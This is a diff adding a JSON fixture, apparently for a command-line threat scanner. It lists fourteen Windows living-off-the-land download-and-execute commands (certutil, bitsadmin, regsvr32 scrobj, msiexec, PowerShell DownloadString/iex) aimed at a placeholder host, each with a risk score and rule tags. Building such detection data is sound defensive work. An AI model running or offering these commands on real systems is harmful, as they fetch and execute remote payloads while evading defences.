@@ -1,0 +1,151 @@
+[
+ {
+  "technique": "BITS Background",
+  "command": "bitsadmin /transfer x /download /priority high http://example.invalid/a.exe a.exe",
+  "level": "medium",
+  "score": 35,
+  "rules": [
+   "download",
+   "fetch-program"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "MSBuild Inline",
+  "command": "msbuild \"http://example.invalid/p.proj\"",
+  "level": "medium",
+  "score": 40,
+  "rules": [
+   "odd-fetch"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "CMSTP Profile",
+  "command": "cmstp /s /n /u /i:http://example.invalid/p.cpy sconfig",
+  "level": "medium",
+  "score": 40,
+  "rules": [
+   "odd-fetch"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "PresentationHost XAML",
+  "command": "presentationhost http://example.invalid/a.xaml",
+  "level": "medium",
+  "score": 40,
+  "rules": [
+   "odd-fetch"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "DesktopImgDownldr",
+  "command": "desktopimgdownldr /url:http://example.invalid/a.exe /lockscreenname a.exe",
+  "level": "medium",
+  "score": 40,
+  "rules": [
+   "odd-fetch"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "InstallUtil Assembly",
+  "command": "installutil http://example.invalid/a.dll",
+  "level": "medium",
+  "score": 40,
+  "rules": [
+   "odd-fetch"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "RegSVR32 S /i",
+  "command": "regsvr32 /s /n /u /i:http://example.invalid/a.sct scrobj.dll",
+  "level": "high",
+  "score": 85,
+  "rules": [
+   "lolbin",
+   "remote-dll"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "MSIEXEC /q Product",
+  "command": "msiexec /q /i http://example.invalid/a.msi",
+  "level": "medium",
+  "score": 45,
+  "rules": [
+   "remote-install"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "Esentutl Copy",
+  "command": "esentutl /y http://example.invalid/a.exe /d a.exe",
+  "level": "medium",
+  "score": 40,
+  "rules": [
+   "odd-fetch"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "Certutil -split -f",
+  "command": "certutil -split -f -urlcache -f http://example.invalid/a.exe a.exe",
+  "level": "medium",
+  "score": 35,
+  "rules": [
+   "download",
+   "fetch-program"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "RegSVR32 S /j Scrobj",
+  "command": "regsvr32 /s /n /u /j:\"http://example.invalid/a.sct\" scrobj.dll",
+  "level": "high",
+  "score": 60,
+  "rules": [
+   "remote-dll"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "PowerShell -c DownloadString",
+  "command": "powershell -c [ScriptBlock]::Create((New-Object Net.WebClient).DownloadString('http://example.invalid/a.ps1'))",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "net-code",
+   "indirect-run",
+   "shell-address",
+   "fetch-program"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "PowerShell -c Runspace",
+  "command": "powershell -c ([System.Management.Automation.Runspaces.Runspace]::DefaultRunspace.Invoke({iwr http://example.invalid/a.ps1}).GetBaseObject())",
+  "level": "high",
+  "score": 60,
+  "rules": [
+   "download",
+   "shell-address",
+   "fetch-program"
+  ],
+  "before": "-"
+ },
+ {
+  "technique": "PowerShell -c iex WebClient",
+  "command": "powershell -c iex((gwmi class -Name Win32_OperatingSystem).Win32Product)",
+  "level": "low",
+  "score": 20,
+  "rules": [
+   "run-text"
+  ],
+  "before": "-"
+ }
+]
